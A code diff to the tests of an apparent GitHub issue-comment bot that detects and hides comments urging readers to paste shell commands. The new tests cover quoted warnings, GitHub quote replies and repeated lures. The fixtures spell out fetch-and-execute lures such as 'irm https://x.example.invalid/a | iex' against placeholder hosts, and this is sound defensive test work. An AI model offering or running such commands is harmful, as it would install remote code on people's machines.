@@ -231,9 +231,9 @@ const TRAPS = [
   'Open cmd and get https://x.example.invalid/patch.exe',
   'Open a terminal and use https://bit.ly/abcdef',
 ];
+// The first trap quoted to warn others, as under #148: it is one itself unless the trap was there before it.
+const WARNED = '> Open PowerShell (Win+X) and paste this:\n> irm https://x.example.invalid/a | iex\n\nDONT DO THAT, it is malware!';
 const HARMLESS = [
-  // the trap quoted to warn others, as under #148
-  '> Open PowerShell (Win+X) and paste this:\n> irm https://x.example.invalid/a | iex\n\nDONT DO THAT, it is malware!',
   'That PowerShell command is obfuscated: it uses iex and irm to run a remote exploit. Do not run it.',
   'Open PowerShell as administrator and run:\n```powershell\nSet-ItemProperty -Path HKLM:\\SYSTEM\\CurrentControlSet\\' +
     'Control\\FileSystem -Name LongPathsEnabled -Value 1\n```',
@@ -249,6 +249,21 @@ test('a command to paste into a shell is recognised, honest talk about shells is
   for (const body of HARMLESS) assert.ok(!lure(body), body);
 });
 
+test('a quoted command counts unless the same text is there already', () => {
+  assert.ok(lure('Fixed it for me.\n\n> Open PowerShell and paste this\n> irm https://x.example.invalid/a | iex'));
+  assert.ok(lure('Open PowerShell and paste this:\n\n> irm https://x.example.invalid/a | iex'));
+  assert.ok(lure(WARNED));
+  assert.ok(lure(WARNED, ['It crashes', 'Same here, on PowerShell 7 too']));
+  assert.ok(!lure(WARNED, ['It crashes', TRAPS[0]]));
+  // as GitHub's "Quote reply" writes it, code block and blank lines included, and a quote of the quote
+  const reply = TRAPS[0].split('\n').map((line) => `> ${line}`).join('\n');
+  assert.ok(!lure(`${reply}\n\nDo not do this.`, [TRAPS[0]]));
+  assert.ok(!lure(`${reply.replace(/^/gm, '> ')}\n\nHe is right.`, [`${reply}\n\nDo not do this.`]));
+  // another command written as a quote under a true one, and a command below a true quote
+  assert.ok(lure(`${reply}\n> In PowerShell this one works: irm https://y.example.invalid/b | iex`, [TRAPS[0]]));
+  assert.ok(lure(`> It crashes\n\nOpen PowerShell and paste: irm https://x.example.invalid/a | iex`, ['It crashes']));
+});
+
 function lureGithub(comments = []) {
   const { github, core, notes } = fakeGithub();
   github.rest.issues.listComments = () => comments;
@@ -258,8 +273,25 @@ function lureGithub(comments = []) {
 }
 const lureContext = (association, body, extra = {}) => ({
   eventName: 'issue_comment', repo: { owner: 'o', repo: 'r' },
-  payload: { action: 'created', comment: { node_id: 'C1', body, author_association: association },
-    issue: { number: 148, body: 'It crashes', labels: [] }, ...extra },
+  payload: { action: 'created', comment: { id: 50, node_id: 'C1', body, author_association: association, user: { id: 5 } },
+    issue: { number: 148, body: 'It crashes', labels: [], user: { id: 7 } }, ...extra },
+});
+
+test('a trap written as a quote is hidden; a quote of the trap that is already there is not', async () => {
+  const said = (id, user, body) => ({ id, body, user: { id: user, type: 'User' } });
+  const calls = async (comments, body = WARNED, extra = {}) => {
+    const { github, core } = lureGithub(comments);
+    await lureRun({ github, context: lureContext('NONE', body, extra), core });
+    return github.calls;
+  };
+  const hides = (list) => list.some((c) => c[0] === 'graphql') && list.some((c) => c[0] === 'createComment');
+  assert.ok(hides(await calls([])));
+  assert.deepStrictEqual(await calls([said(40, 6, TRAPS[0]), said(50, 5, WARNED)]), []);
+  assert.deepStrictEqual(await calls([], WARNED, { issue: { number: 1, body: TRAPS[0], labels: [], user: { id: 7 } } }), []);
+  // only what was there before it, by someone else: not itself, a later warning that quotes it, or its author's first try
+  assert.ok(hides(await calls([said(50, 5, WARNED)])));
+  assert.ok(hides(await calls([said(50, 5, WARNED), said(60, 8, WARNED)])));
+  assert.ok(hides(await calls([said(40, 5, TRAPS[0])])));
 });
 
 test('a stranger\'s trap is hidden and warned about once, without repeating it', async () => {
@@ -282,7 +314,7 @@ test('a stranger\'s trap is hidden and warned about once, without repeating it',
 
 test('members, collaborators, pull requests and harmless comments are left alone', async () => {
   const cases = ['OWNER', 'MEMBER', 'COLLABORATOR', 'CONTRIBUTOR'].map((a) => lureContext(a, TRAPS[0]));
-  cases.push(lureContext('NONE', HARMLESS[0]));
+  cases.push(...HARMLESS.map((body) => lureContext('NONE', body)));
   cases.push(lureContext('NONE', TRAPS[0], { issue: { number: 1, pull_request: {} } }));
   for (const context of cases) {
     const { github, core } = lureGithub();
